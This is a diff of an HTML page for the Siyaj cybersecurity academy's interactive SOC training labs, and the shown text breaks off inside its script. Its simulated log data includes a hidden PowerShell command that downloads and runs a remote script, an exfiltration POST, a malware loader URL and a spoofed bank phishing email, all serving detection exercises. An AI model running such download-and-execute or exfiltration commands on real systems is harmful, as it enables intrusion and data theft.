@@ -3,38 +3,95 @@
 <head>
   <meta charset="UTF-8" />
   <meta name="viewport" content="width=device-width, initial-scale=1.0, viewport-fit=cover" />
-  <title>أكاديمية سياج للأمن السيبراني | Siyaj SOC, SIEM & CTF Academy</title>
-  <meta name="description" content="أكاديمية سياج العملية لتعلم عمليات الأمن السيبراني (SOC Tier 1)، تحليل السجلات عبر SIEM وSplunk، صيد التهديدات، وتحديات CTF باللغتين العربية والإنجليزية." />
+  <title>أكاديمية سياج التفاعلية | Siyaj Interactive SOC, Splunk & CTF Labs</title>
+  <meta name="description" content="مختبرات أمن سيبراني تفاعلية حقيقية: محرك استعلامات Splunk SPL، طرفية تحقيق رقمي DFIR Terminal، وتحديات CTF مع نظام نقاط ورتب." />
   <link rel="canonical" href="https://www.siyaj.cloud/academy.html" />
   <link rel="icon" type="image/png" href="assets/logo.png" />
   <link rel="preconnect" href="https://fonts.googleapis.com" />
   <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin />
   <link href="https://fonts.googleapis.com/css2?family=Cairo:wght@500;700;800;900&family=Plus+Jakarta+Sans:wght@500;700;800&family=JetBrains+Mono:wght@500;700&display=swap" rel="stylesheet" />
   <link rel="stylesheet" href="assets/styles.css" />
-  <script type="application/ld+json">
-  {
-    "@context": "https://schema.org",
-    "@type": "BreadcrumbList",
-    "itemListElement": [
-      { "@type": "ListItem", "position": 1, "name": "Siyaj", "item": "https://www.siyaj.cloud/" },
-      { "@type": "ListItem", "position": 2, "name": "Siyaj Academy", "item": "https://www.siyaj.cloud/academy.html" }
-    ]
-  }
-  </script>
+  <style>
+    .arena-bar{display:grid;grid-template-columns:1.2fr 1fr auto;gap:14px;align-items:center;background:linear-gradient(135deg,rgba(12,22,43,.95),rgba(17,31,59,.92));border:1px solid rgba(0,229,255,.28);border-radius:20px;padding:18px 20px;margin:20px 0;}
+    .xp-track{height:10px;border-radius:999px;background:#040812;border:1px solid var(--border);overflow:hidden;margin-top:8px;}
+    .xp-fill{height:100%;width:0%;background:linear-gradient(90deg,#00e5ff,#10b981);transition:width .35s ease;}
+    .rank-pill{display:inline-flex;align-items:center;gap:6px;padding:6px 12px;border-radius:999px;background:rgba(245,158,11,.14);border:1px solid rgba(245,158,11,.4);color:var(--gold);font-size:.8rem;font-weight:900;}
+    .room-tabs{display:grid;grid-template-columns:repeat(3,minmax(0,1fr));gap:12px;margin-bottom:22px;}
+    .room-tab{text-align:start;padding:16px;border-radius:16px;background:var(--card);border:1px solid var(--border);color:var(--txt);cursor:pointer;transition:.2s;font-family:inherit;display:flex;flex-direction:column;gap:6px;}
+    .room-tab:hover{border-color:rgba(0,229,255,.45);}
+    .room-tab.active{background:linear-gradient(155deg,rgba(0,229,255,.14),rgba(16,185,129,.08));border-color:var(--cyan);box-shadow:0 10px 28px rgba(0,229,255,.12);}
+    .room-tab .rt-top{display:flex;justify-content:space-between;align-items:center;gap:8px;width:100%;}
+    .room-tab strong{font-size:.96rem;}
+    .room-tab span.rt-sub{font-size:.78rem;color:var(--muted);}
+    .room-panel{display:none;}
+    .room-panel.active{display:block;}
+    .lab-split{display:grid;grid-template-columns:1.35fr .95fr;gap:18px;align-items:start;}
+    .lab-box{background:var(--card);border:1px solid var(--border);border-radius:20px;overflow:hidden;}
+    .lab-head{padding:14px 16px;background:rgba(4,8,18,.78);border-bottom:1px solid var(--border);display:flex;align-items:center;justify-content:space-between;gap:10px;flex-wrap:wrap;}
+    .lab-body{padding:16px;}
+    /* Splunk Workbench */
+    .spl-bar{display:flex;gap:8px;margin-bottom:10px;direction:ltr;}
+    .spl-input{flex:1;min-width:0;font-family:"JetBrains Mono",monospace;font-size:.82rem;padding:11px 13px;border-radius:12px;background:#040812;border:1px solid rgba(0,229,255,.32);color:#7dd3fc;outline:none;direction:ltr;text-align:left;}
+    .spl-input:focus{border-color:var(--cyan);box-shadow:0 0 0 2px rgba(0,229,255,.15);}
+    .quick-cmds{display:flex;flex-wrap:wrap;gap:6px;margin-bottom:12px;direction:ltr;}
+    .cmd-chip{font-family:"JetBrains Mono",monospace;font-size:.72rem;padding:5px 9px;border-radius:8px;background:#071022;border:1px solid var(--border);color:#cbd5e1;cursor:pointer;transition:.15s;}
+    .cmd-chip:hover{border-color:var(--cyan);color:var(--cyan);}
+    .log-wrap{max-height:420px;overflow:auto;border:1px solid var(--border);border-radius:12px;background:#040812;direction:ltr;text-align:left;}
+    .log-table{width:100%;border-collapse:collapse;font-family:"JetBrains Mono",monospace;font-size:.74rem;}
+    .log-table th{position:sticky;top:0;background:#0b152b;color:var(--cyan);padding:9px 10px;border-bottom:1px solid var(--border);text-align:left;white-space:nowrap;}
+    .log-table td{padding:8px 10px;border-bottom:1px solid rgba(148,163,184,.1);color:#e2e8f0;vertical-align:top;word-break:break-word;}
+    .log-table tr:hover td{background:rgba(0,229,255,.05);}
+    .sev-high{color:#f87171;font-weight:700;}
+    .sev-med{color:#fbbf24;font-weight:700;}
+    .sev-low{color:#34d399;}
+    /* Interactive Terminal */
+    .term-screen{background:#030711;border:1px solid rgba(16,185,129,.35);border-radius:14px;padding:14px;font-family:"JetBrains Mono",monospace;font-size:.78rem;line-height:1.6;color:#d1fae5;height:360px;overflow-y:auto;direction:ltr;text-align:left;white-space:pre-wrap;word-break:break-word;}
+    .term-line-cmd{color:#38bdf8;font-weight:700;}
+    .term-line-err{color:#f87171;}
+    .term-line-flag{color:#fbbf24;font-weight:700;}
+    .term-input-row{display:flex;align-items:center;gap:8px;margin-top:10px;background:#040812;border:1px solid var(--border);border-radius:12px;padding:6px 10px;direction:ltr;}
+    .term-prompt{font-family:"JetBrains Mono",monospace;font-size:.8rem;color:var(--emerald);font-weight:700;white-space:nowrap;}
+    .term-input{flex:1;min-width:0;background:transparent;border:none;color:#f8fafc;font-family:"JetBrains Mono",monospace;font-size:.82rem;outline:none;direction:ltr;text-align:left;}
+    /* Tasks & Flags */
+    .task-card{background:rgba(5,9,20,.65);border:1px solid var(--border);border-radius:14px;padding:14px;margin-bottom:12px;transition:.2s;}
+    .task-card.solved{border-color:rgba(16,185,129,.5);background:rgba(16,185,129,.07);}
+    .task-head{display:flex;justify-content:space-between;align-items:center;gap:8px;margin-bottom:6px;}
+    .task-xp{font-size:.72rem;font-weight:800;padding:3px 9px;border-radius:999px;background:rgba(0,229,255,.12);color:var(--cyan);}
+    .task-card.solved .task-xp{background:rgba(16,185,129,.2);color:var(--emerald);}
+    .task-q{font-size:.86rem;color:#e2e8f0;margin-bottom:10px;line-height:1.55;}
+    .flag-row{display:flex;gap:8px;direction:ltr;}
+    .flag-input{flex:1;min-width:0;padding:9px 11px;border-radius:10px;background:#040812;border:1px solid var(--border);color:var(--txt);font-family:"JetBrains Mono",monospace;font-size:.79rem;outline:none;direction:ltr;text-align:left;}
+    .flag-input:focus{border-color:var(--cyan);}
+    .task-msg{font-size:.76rem;margin-top:7px;min-height:16px;}
+    .task-msg.ok{color:var(--emerald);font-weight:700;}
+    .task-msg.err{color:var(--red);}
+    .hint-btn{background:none;border:none;color:var(--gold);font-size:.75rem;font-weight:700;cursor:pointer;margin-top:6px;padding:0;font-family:inherit;}
+    .hint-box{display:none;margin-top:6px;padding:8px 10px;border-radius:9px;background:rgba(245,158,11,.1);border:1px dashed rgba(245,158,11,.38);font-size:.77rem;color:#fde68a;}
+    .eml-box{font-family:"JetBrains Mono",monospace;font-size:.75rem;background:#040812;border:1px solid var(--border);border-radius:12px;padding:14px;direction:ltr;text-align:left;overflow-x:auto;line-height:1.65;color:#cbd5e1;white-space:pre-wrap;}
+    .eml-bad{color:#f87171;font-weight:700;}
+    .eml-warn{color:#fbbf24;font-weight:700;}
+    @media(max-width:960px){
+      .arena-bar,.room-tabs,.lab-split{grid-template-columns:1fr;}
+    }
+    @media(max-width:640px){
+      .spl-bar,.flag-row{flex-direction:column;}
+      .spl-bar .btn,.flag-row .btn{width:100%;}
+      .term-screen{height:300px;font-size:.73rem;}
+    }
+  </style>
 </head>
 <body>
   <header class="navbar">
     <div class="container nav-inner">
       <a href="/" class="brand">
         <img src="assets/logo.png" alt="Siyaj Logo" />
-        <span data-ac="brand">أكاديمية سياج</span>
+        <span data-ac="brand">أكاديمية سياج التفاعلية</span>
       </a>
       <nav class="nav-links">
         <a href="/" data-ac="navHome">الرئيسية</a>
-        <a href="#tracks" data-ac="navTracks">المسارات العملية</a>
-        <a href="#labs" data-ac="navLabs">مختبرات Splunk و SOC</a>
-        <a href="#ctf" data-ac="navCtf">مسار CTF</a>
+        <a href="#arena" class="active" data-ac="navArena">مختبرات العمليات (Labs)</a>
         <a href="portal.html" data-ac="navPortal">بوابة الويب</a>
+        <a href="/#contact" data-ac="navContact">تواصل معنا</a>
       </nav>
       <div class="nav-actions">
         <button id="acLangBtn" class="btn btn-ghost" type="button">EN</button>
@@ -43,60 +100,149 @@
     </div>
   </header>
 
-  <main>
-    <section class="academy-hero">
-      <div class="container">
-        <div class="hero-box">
-          <div class="badge-live"><span class="dot"></span><span data-ac="badge">SOC • SIEM / Splunk • Threat Hunting • CTF</span></div>
-          <h1 data-ac="heroH1">أكاديمية سياج للعمليات الأمنية والدفاع السيبراني العملي</h1>
-          <p data-ac="heroP">منهج تطبيقي يجمع بين التأسيس الدفاعي القوي والسيناريوهات الواقعية في تحليل تنبيهات SOC، كتابة استعلامات Splunk SPL وقواعد Sigma، فحص الملفات والروابط الخبيثة، وحل تحديات CTF.</p>
-          <div class="hero-cta" style="margin-top:20px;margin-bottom:0">
-            <a href="#tracks" class="btn btn-primary" data-ac="ctaTracks">استكشف المسارات الأربعة</a>
-            <a href="#labs" class="btn btn-ghost" data-ac="ctaLabs">جرّب استعلامات Splunk</a>
-            <a href="portal.html" class="btn btn-gold" data-ac="ctaPortal">افتح بوابة الفحص العملي</a>
+  <main id="arena" class="container" style="padding-bottom:48px">
+    <!-- Top Progress & Gamification Bar -->
+    <section class="arena-bar">
+      <div>
+        <div class="sec-kicker" data-ac="kicker">HANDS-ON SOC • SPLUNK SIEM • DFIR TERMINAL • CTF</div>
+        <h1 style="font-size:clamp(1.35rem,2.6vw,1.95rem);font-weight:900;line-height:1.25" data-ac="title">ساحة التدريب السيبراني العملي (Siyaj Labs)</h1>
+        <p style="font-size:.86rem;color:var(--muted);margin-top:4px" data-ac="sub">طبّق بنفسك كما في TryHackMe: اكتب استعلامات Splunk SPL حقيقية، شغّل أوامر الـ Terminal على ملفات حادث فعلي، واستخرج الأعلام (Flags).</p>
+      </div>
+      <div>
+        <div style="display:flex;justify-content:space-between;align-items:center;gap:8px;flex-wrap:wrap">
+          <span class="rank-pill" id="rankBadge">&#128737; SOC Trainee</span>
+          <strong style="font-size:.86rem;color:var(--cyan)"><span id="xpVal">0</span> / 1000 XP (<span id="solvedVal">0</span>/10)</strong>
+        </div>
+        <div class="xp-track"><div class="xp-fill" id="xpFill"></div></div>
+      </div>
+      <div>
+        <button id="resetLabBtn" class="btn btn-ghost" type="button" style="width:100%" data-ac="resetBtn">إعادة ضبط التقدم</button>
+      </div>
+    </section>
+
+    <!-- 3 Interactive Rooms Selector -->
+    <div class="room-tabs" role="tablist">
+      <button class="room-tab active" data-room="room1" type="button">
+        <div class="rt-top"><span class="track-badge">ROOM 01 • SPLUNK SIEM</span><span class="pill-ok" id="r1Stat">0/4</span></div>
+        <strong data-ac="r1Title">تحقيق هجوم حي عبر Splunk SPL</strong>
+        <span class="rt-sub" data-ac="r1Sub">ابحث داخل سجلات Auth وWindows وDNS واكشف المهاجم وC2</span>
+      </button>
+      <button class="room-tab" data-room="room2" type="button">
+        <div class="rt-top"><span class="track-badge">ROOM 02 • DFIR TERMINAL</span><span class="pill-ok" id="r2Stat">0/3</span></div>
+        <strong data-ac="r2Title">طرفية التحقيق الرقمي وفحص الملفات</strong>
+        <span class="rt-sub" data-ac="r2Sub">شغّل file وsha256sum وstrings وbase64 -d لاستخراج الأعلام</span>
+      </button>
+      <button class="room-tab" data-room="room3" type="button">
+        <div class="rt-top"><span class="track-badge">ROOM 03 • EMAIL & DMARC</span><span class="pill-ok" id="r3Stat">0/3</span></div>
+        <strong data-ac="r3Title">تحليل ترويسات التصيد وSPF/DMARC</strong>
+        <span class="rt-sub" data-ac="r3Sub">افحص ترويسة بريد احتيالي بنكي وحدد نقاط الفشل والانتحال</span>
+      </button>
+    </div>
+
+    <!-- ROOM 1: LIVE SPLUNK SIEM WORKBENCH -->
+    <section id="room1" class="room-panel active">
+      <div class="lab-split">
+        <div class="lab-box">
+          <div class="lab-head">
+            <strong data-ac="splHead">محرك بحث السجلات (Siyaj SPL Simulator)</strong>
+            <span style="font-size:.78rem;color:var(--emerald)" id="splCount">24 Events Indexed</span>
           </div>
+          <div class="lab-body">
+            <div class="spl-bar">
+              <input id="splInput" class="spl-input" type="text" value="index=*" placeholder="index=auth action=failure | stats count by src_ip" />
+              <button id="splRunBtn" class="btn btn-primary" type="button" data-ac="runQuery">تشغيل الاستعلام</button>
+            </div>
+            <div class="quick-cmds">
+              <button class="cmd-chip spl-preset" data-q="index=*" type="button">index=*</button>
+              <button class="cmd-chip spl-preset" data-q="index=auth action=failure | stats count by src_ip" type="button">Brute-Force Stats</button>
+              <button class="cmd-chip spl-preset" data-q="index=auth action=success" type="button">Auth Success</button>
+              <button class="cmd-chip spl-preset" data-q="index=windows event_id=4688" type="button">Win Event 4688</button>
+              <button class="cmd-chip spl-preset" data-q="index=dns" type="button">index=dns</button>
+              <button class="cmd-chip spl-preset" data-q="index=proxy" type="button">index=proxy</button>
+            </div>
+            <div class="log-wrap" id="splResults"></div>
+          </div>
+        </div>
+        <div class="lab-box">
+          <div class="lab-head">
+            <strong data-ac="r1TasksHead">مهام التحقيق (أدخل الإجابات للتحقق)</strong>
+            <span class="track-badge">400 XP</span>
+          </div>
+          <div class="lab-body" id="room1Tasks"></div>
         </div>
       </div>
     </section>
 
-    <section id="tracks" class="section">
-      <div class="container">
-        <div class="sec-head">
-          <div>
-            <div class="sec-kicker" data-ac="tracksKicker">CORE TRAINING TRACKS</div>
-            <h2 data-ac="tracksTitle">المسارات الاحترافية في أكاديمية سياج</h2>
+    <!-- ROOM 2: INTERACTIVE DFIR TERMINAL -->
+    <section id="room2" class="room-panel">
+      <div class="lab-split">
+        <div class="lab-box">
+          <div class="lab-head">
+            <strong data-ac="termHead">طرفية سياج للتحقيق الرقمي (analyst@siyaj-soc:~/evidence)</strong>
+            <button id="termClearBtn" class="btn btn-ghost" style="padding:5px 10px;font-size:.75rem" type="button">clear</button>
           </div>
-          <p data-ac="tracksSub">مصممة لرفع جاهزيتك العملية كمحلل أمن سيبراني (SOC Analyst) وباحث دفاعي عبر خطوات واضحة قابلة للتطبيق.</p>
+          <div class="lab-body">
+            <div class="quick-cmds">
+              <button class="cmd-chip term-preset" data-c="help" type="button">help</button>
+              <button class="cmd-chip term-preset" data-c="ls" type="button">ls</button>
+              <button class="cmd-chip term-preset" data-c="cat README.txt" type="button">cat README.txt</button>
+              <button class="cmd-chip term-preset" data-c="file invoice_2026.pdf.exe" type="button">file invoice_2026.pdf.exe</button>
+              <button class="cmd-chip term-preset" data-c="strings invoice_2026.pdf.exe" type="button">strings invoice_2026.pdf.exe</button>
+              <button class="cmd-chip term-preset" data-c="sha256sum invoice_2026.pdf.exe" type="button">sha256sum</button>
+              <button class="cmd-chip term-preset" data-c="base64 -d encoded_c2.b64" type="button">base64 -d encoded_c2.b64</button>
+            </div>
+            <div id="termScreen" class="term-screen"></div>
+            <div class="term-input-row">
+              <span class="term-prompt">analyst@siyaj:~/evidence$</span>
+              <input id="termInput" class="term-input" type="text" autocomplete="off" spellcheck="false" placeholder="Type command (e.g. ls, file invoice_2026.pdf.exe)..." />
+              <button id="termRunBtn" class="btn btn-primary" style="padding:6px 12px;font-size:.78rem" type="button">Run</button>
+            </div>
+          </div>
         </div>
-        <div class="cards-grid" id="tracksGrid"></div>
+        <div class="lab-box">
+          <div class="lab-head">
+            <strong data-ac="r2TasksHead">مهام فحص الأدلة واستخراج الأعلام</strong>
+            <span class="track-badge">300 XP</span>
+          </div>
+          <div class="lab-body" id="room2Tasks"></div>
+        </div>
       </div>
     </section>
 
-    <section id="labs" class="section">
-      <div class="container">
-        <div class="sec-head">
-          <div>
-            <div class="sec-kicker" data-ac="labsKicker">HANDS-ON SIEM & DETECTION LABS</div>
-            <h2 data-ac="labsTitle">مختبرات SIEM و Splunk وقواعد الرصد</h2>
+    <!-- ROOM 3: EMAIL HEADERS & DMARC FORENSICS -->
+    <section id="room3" class="room-panel">
+      <div class="lab-split">
+        <div class="lab-box">
+          <div class="lab-head">
+            <strong data-ac="emlHead">دليل بريد تصيّد خام (phishing_alert.eml)</strong>
+            <span class="track-badge">RAW HEADERS</span>
           </div>
-          <p data-ac="labsSub">نماذج استعلامات عملية حقيقية لتحليل محاولات التخمين، رصد الروابط المشبوهة، وفحص البصمات الرقمية.</p>
-        </div>
-        <div class="cards-grid" id="labsGrid"></div>
-      </div>
-    </section>
+          <div class="lab-body">
+            <div class="eml-box">Delivered-To: finance@target-corp.eg
+Received: from mail-relay-09.nbe-verify-eg.top (194.26.135.88)
+        by mx.siyaj.cloud with ESMTPS id 884a91f
+Return-Path: &lt;<span class="eml-bad">bounce@nbe-verify-eg.top</span>&gt;
+From: "National Bank Security" &lt;alerts@nbe.com.eg&gt;
+Reply-To: <span class="eml-warn">verify-desk@proton-drop.xyz</span>
+Subject: [URGENT] Account Suspended - Verify OTP Immediately
+Authentication-Results: mx.siyaj.cloud;
+        <span class="eml-bad">spf=fail</span> (sender IP 194.26.135.88 is not authorized by nbe.com.eg);
+        <span class="eml-bad">dkim=fail</span> (signature verification failed);
+        <span class="eml-bad">dmarc=fail</span> (p=none dis=none) header.from=nbe.com.eg
+X-Siyaj-Verdict: CRITICAL_SPOOFING (Score: 96/100)
 
-    <section id="ctf" class="section">
-      <div class="container">
-        <div class="contact-card">
-          <div>
-            <div class="sec-kicker" data-ac="ctfKicker">CAPTURE THE FLAG & PRACTICAL ARENA</div>
-            <h2 data-ac="ctfTitle">تحديات CTF والتحقيق الرقمي (DFIR)</h2>
-            <p class="contact-sub" data-ac="ctfDesc">تدرّب على تحليل ملفات PCAP، استخراج مؤشرات الاختراق (IOCs)، فحص Magic-Bytes وSHA-256، وتتبع سلاسل التصيد — وشارك مقترحاتك أو تحدياتك مباشرة مع فريق الأكاديمية.</p>
+-- Body Snippet --
+Dear Customer, click here to unlock your card:
+https://nbe-verify-eg.top/login?token=otp_steal
+X-Forensic-Note: Enforcement policy needed on DNS _dmarc record: p=reject</div>
           </div>
-          <div class="contact-actions">
-            <a href="mailto:support@siyaj.cloud?subject=Siyaj%20Academy%20CTF" class="btn btn-primary" data-ac="ctfBtn">تواصل مع الأكاديمية</a>
-            <a href="/" class="btn btn-ghost" data-ac="backHome">العودة لمنصة سياج</a>
+        </div>
+        <div class="lab-box">
+          <div class="lab-head">
+            <strong data-ac="r3TasksHead">مهام تحليل التصيد وحماية النطاق</strong>
+            <span class="track-badge">300 XP</span>
           </div>
+          <div class="lab-body" id="room3Tasks"></div>
         </div>
       </div>
     </section>
@@ -104,7 +250,7 @@
 
   <footer class="footer">
     <div class="container footer-inner">
-      <div>&copy; 2026 <strong style="color:var(--txt)">Siyaj Cybersecurity Academy</strong> — www.siyaj.cloud</div>
+      <div>&copy; 2026 <strong style="color:var(--txt)">Siyaj Interactive Cybersecurity Academy</strong> — www.siyaj.cloud</div>
       <div class="footer-links">
         <a href="/" data-ac="navHome">الرئيسية</a>
         <a href="portal.html" data-ac="navPortal">بوابة الويب</a>
@@ -116,78 +262,425 @@
 
   <script>
   (function () {
-    const DICT = {
-      ar: {
-        brand: "أكاديمية سياج", navHome: "الرئيسية", navTracks: "المسارات العملية", navLabs: "مختبرات Splunk و SOC", navCtf: "مسار CTF", navPortal: "بوابة الويب", navDownload: "تحميل سياج",
-        badge: "SOC • SIEM / Splunk • Threat Hunting • CTF",
-        heroH1: "أكاديمية سياج للعمليات الأمنية والدفاع السيبراني العملي",
-        heroP: "منهج تطبيقي يجمع بين التأسيس الدفاعي القوي والسيناريوهات الواقعية في تحليل تنبيهات SOC، كتابة استعلامات Splunk SPL وقواعد Sigma، فحص الملفات والروابط الخبيثة، وحل تحديات CTF.",
-        ctaTracks: "استكشف المسارات الأربعة", ctaLabs: "جرّب استعلامات Splunk", ctaPortal: "افتح بوابة الفحص العملي",
-        tracksKicker: "CORE TRAINING TRACKS", tracksTitle: "المسارات الاحترافية في أكاديمية سياج", tracksSub: "مصممة لرفع جاهزيتك العملية كمحلل أمن سيبراني وباحث دفاعي عبر خطوات واضحة قابلة للتطبيق.",
-        labsKicker: "HANDS-ON SIEM & DETECTION LABS", labsTitle: "مختبرات SIEM و Splunk وقواعد الرصد", labsSub: "نماذج استعلامات عملية حقيقية لتحليل محاولات التخمين، رصد الروابط المشبوهة، وفحص البصمات الرقمية.",
-        ctfKicker: "CAPTURE THE FLAG & PRACTICAL ARENA", ctfTitle: "تحديات CTF والتحقيق الرقمي (DFIR)",
-        ctfDesc: "تدرّب على تحليل ملفات PCAP، استخراج مؤشرات الاختراق (IOCs)، فحص Magic-Bytes وSHA-256، وتتبع سلاسل التصيد — وشارك مقترحاتك مباشرة مع فريق الأكاديمية.",
-        ctfBtn: "تواصل مع الأكاديمية", backHome: "العودة لمنصة سياج", privacy: "سياسة الخصوصية",
-        tracks: [
-          { tag: "TRACK 01 • SOC TIER 1", title: "عمليات مركز الأمن السيبراني (SOC)", desc: "فرز التنبيهات (Triage)، التمييز بين True/False Positive، وكتابة تقارير الحوادث والتصعيد الاحترافي.", items: ["دورة حياة الحادث الأمني (PICERL)", "تحليل رسائل التصيد وترويسات SPF/DKIM/DMARC", "توثيق مؤشرات الاختراق (IOCs) والتقارير التنفيذية"] },
-          { tag: "TRACK 02 • SIEM & SPLUNK", title: "تحليل السجلات عبر SIEM و Splunk", desc: "بناء لوحات مراقبة حية وكتابة استعلامات SPL لكشف الأنشطة الشاذة والوصول غير المصرح به.", items: ["استعلامات SPL للبحث والإحصاء (stats, eval, rex)", "رصد هجمات Brute-Force وPassword Spraying", "ربط سجلات الجدار الناري والـ DNS وWindows Events"] },
-          { tag: "TRACK 03 • THREAT HUNTING", title: "صيد التهديدات وتحليل الملفات والروابط", desc: "التعامل الآمن مع الملفات التنفيذية والمضغوطة والروابط المشبوهة باستخدام البصمات والعزل السحابي.", items: ["فحص الترويسات الثنائية (Magic-Bytes) وSHA-256", "تحليل سلاسل التحويل عبر urlscan.io وVirusTotal", "رسم السلوك على مصفوفة MITRE ATT&CK"] },
-          { tag: "TRACK 04 • CTF & FORENSICS", title: "تحديات CTF والتحقيق الرقمي", desc: "تطبيق عملي لحل الألغاز الأمنية واستخراج الأدلة من الشبكات والأنظمة والويب.", items: ["تحليل حزم الشبكة (Wireshark / PCAP)", "فحص أمان تطبيقات الويب (OWASP Top 10)", "حماية الهوية الرقمية والمصادقة متعددة العوامل (MFA)"] }
-        ],
-        labs: [
-          { tag: "SPLUNK SPL • AUTH", title: "كشف محاولات التخمين (Brute-Force)", desc: "استعلام عملي لرصد عناوين IP التي تتجاوز 10 محاولات دخول فاشلة خلال 5 دقائق:", code: "index=security sourcetype=auth_logs action=failure\n| bin _time span=5m\n| stats count as failed_attempts by _time, src_ip, user\n| where failed_attempts >= 10\n| sort - failed_attempts" },
-          { tag: "SPLUNK SPL • DNS", title: "رصد نطاقات التصيد والـ DNS الشاذ", desc: "استعلام لكشف الاستعلامات المتكررة لنطاقات حديثة أو عالية الخطورة عبر سجلات الجدار الناري:", code: "index=network sourcetype=dns_logs\n| eval tld=mvindex(split(query,\".\"),-1)\n| where match(tld, \"^(xyz|top|click|zip|tk)$\")\n| stats count dc(src_ip) as hosts by query, tld\n| sort - count" },
-          { tag: "FILE TRIAGE • CLI", title: "التحقق من بصمة SHA-256 قبل التشغيل", desc: "أمر سريع للتحقق من سلامة أي ملف محمّل ومطابقته مع البصمة الرسمية قبل التنفيذ:", code: "# PowerShell (Windows)\nGet-FileHash .\\siyaj-release.apk -Algorithm SHA256\n\n# Linux / macOS\nsha256sum siyaj-release.apk" }
+    // =========================================================================
+    // 1. REALISTIC CORRELATED SECURITY LOG DATASET (ROOM 1 - SPLUNK SIMULATOR)
+    // =========================================================================
+    const LOGS = [
+      { ts: "2026-12-09 02:10:04", index: "auth", event_id: "4624", action: "success", user: "sara.hr", src_ip: "10.10.2.15", severity: "low", msg: "Normal VPN login from Cairo office" },
+      { ts: "2026-12-09 02:14:11", index: "auth", event_id: "4625", action: "failure", user: "admin", src_ip: "185.220.101.44", severity: "med", msg: "Failed password for admin via SSH" },
+      { ts: "2026-12-09 02:14:13", index: "auth", event_id: "4625", action: "failure", user: "root", src_ip: "185.220.101.44", severity: "med", msg: "Failed password for root via SSH" },
+      { ts: "2026-12-09 02:14:15", index: "auth", event_id: "4625", action: "failure", user: "ahmed.soc", src_ip: "185.220.101.44", severity: "med", msg: "Failed password for ahmed.soc (attempt 1)" },
+      { ts: "2026-12-09 02:14:17", index: "auth", event_id: "4625", action: "failure", user: "ahmed.soc", src_ip: "185.220.101.44", severity: "med", msg: "Failed password for ahmed.soc (attempt 2)" },
+      { ts: "2026-12-09 02:14:19", index: "auth", event_id: "4625", action: "failure", user: "ahmed.soc", src_ip: "185.220.101.44", severity: "med", msg: "Failed password for ahmed.soc (attempt 3)" },
+      { ts: "2026-12-09 02:14:21", index: "auth", event_id: "4625", action: "failure", user: "ahmed.soc", src_ip: "185.220.101.44", severity: "med", msg: "Failed password for ahmed.soc (attempt 4)" },
+      { ts: "2026-12-09 02:14:23", index: "auth", event_id: "4625", action: "failure", user: "ahmed.soc", src_ip: "185.220.101.44", severity: "med", msg: "Failed password for ahmed.soc (attempt 5)" },
+      { ts: "2026-12-09 02:14:24", index: "auth", event_id: "4625", action: "failure", user: "omar.dev", src_ip: "41.44.12.90", severity: "low", msg: "Single typo login failure" },
+      { ts: "2026-12-09 02:14:28", index: "auth", event_id: "4625", action: "failure", user: "ahmed.soc", src_ip: "185.220.101.44", severity: "med", msg: "Failed password for ahmed.soc (attempt 6)" },
+      { ts: "2026-12-09 02:14:35", index: "auth", event_id: "4624", action: "success", user: "ahmed.soc", src_ip: "185.220.101.44", severity: "high", msg: "ALERT: Successful login after brute-force burst!" },
+      { ts: "2026-12-09 02:15:02", index: "windows", event_id: "4688", action: "process_create", user: "ahmed.soc", src_ip: "10.10.5.22", severity: "high", msg: "powershell.exe -nop -w hidden -enc IEX(New-Object Net.WebClient).DownloadString('https://sync-update-cdn.xyz/stage2.ps1')" },
+      { ts: "2026-12-09 02:15:10", index: "windows", event_id: "4688", action: "process_create", user: "SYSTEM", src_ip: "10.10.5.22", severity: "low", msg: "svchost.exe -k netsvcs" },
+      { ts: "2026-12-09 02:15:14", index: "dns", event_id: "DNS_Q", action: "query", user: "ahmed.soc", src_ip: "10.10.5.22", severity: "low", msg: "query=www.google.com type=A status=NOERROR" },
+      { ts: "2026-12-09 02:15:18", index: "dns", event_id: "DNS_Q", action: "query", user: "ahmed.soc", src_ip: "10.10.5.22", severity: "high", msg: "query=sync-update-cdn.xyz type=A status=NOERROR (High-Risk TLD Beaconing)" },
+      { ts: "2026-12-09 02:15:48", index: "dns", event_id: "DNS_Q", action: "query", user: "ahmed.soc", src_ip: "10.10.5.22", severity: "high", msg: "query=sync-update-cdn.xyz type=TXT status=NOERROR (C2 Beacon #2)" },
+      { ts: "2026-12-09 02:16:05", index: "proxy", event_id: "HTTP_POST", action: "allowed", user: "ahmed.soc", src_ip: "10.10.5.22", severity: "high", msg: "POST https://sync-update-cdn.xyz/exfil?tag=SIYAJ{splunk_t1_hunter} bytes_out=48210" },
+      { ts: "2026-12-09 02:16:12", index: "proxy", event_id: "HTTP_GET", action: "allowed", user: "sara.hr", src_ip: "10.10.2.15", severity: "low", msg: "GET https://www.siyaj.cloud/version.json status=200" }
+    ];
+
+    // =========================================================================
+    // 2. VIRTUAL INCIDENT FILESYSTEM (ROOM 2 - DFIR TERMINAL)
+    // =========================================================================
+    const B64_FLAG = btoa("SIYAJ{base64_decoded_ctf}");
+    const VFS = {
+      "README.txt": {
+        type: "ASCII text",
+        sha256: "7a1d9c3f118b4209e2a4c7d6558812ab9900fe12a34c567890abcdef12345678",
+        content: "=== SIYAJ DFIR CASE #2026-09 ===\nAn employee downloaded 'invoice_2026.pdf.exe' and a suspicious file 'encoded_c2.b64'.\nTasks:\n1. Inspect real binary header of invoice_2026.pdf.exe using `file`\n2. Extract hidden strings and flag using `strings invoice_2026.pdf.exe`\n3. Decode the C2 payload using `base64 -d encoded_c2.b64`",
+        strings: ["SIYAJ DFIR CASE #2026-09", "invoice_2026.pdf.exe", "encoded_c2.b64"]
+      },
+      "invoice_2026.pdf.exe": {
+        type: "PE32 executable (GUI) Intel 80386 — Magic-Bytes: 4D 5A (MZ) [SPOOFED PDF!]",
+        sha256: "9f86d081884c7d659a2feaa0c55ad015a3bf4f1b2b0b822cd15d6c15b0f00a08",
+        content: "MZ\u0090\u0000[BINARY PE32 EXECUTABLE — USE `file` OR `strings` INSTEAD OF `cat`]",
+        strings: [
+          "!This program cannot be run in DOS mode.",
+          "KERNEL32.dll",
+          "WinHttpSendRequest",
+          "http://drop.evil-pay.top/loader.bin",
+          "User-Agent: SiyajSimMalware/1.0",
+          "SIYAJ_ARTIFACT_FLAG=SIYAJ{magic_bytes_caught}"
         ]
       },
+      "encoded_c2.b64": {
+        type: "ASCII text (Base64 Encoded Payload)",
+        sha256: "4b227777d4dd1fc61c6f884f48641d02b4d121d3fd328cb08b5531fcacdabf8a",
+        content: B64_FLAG,
+        strings: [B64_FLAG]
+      }
+    };
+
+    // =========================================================================
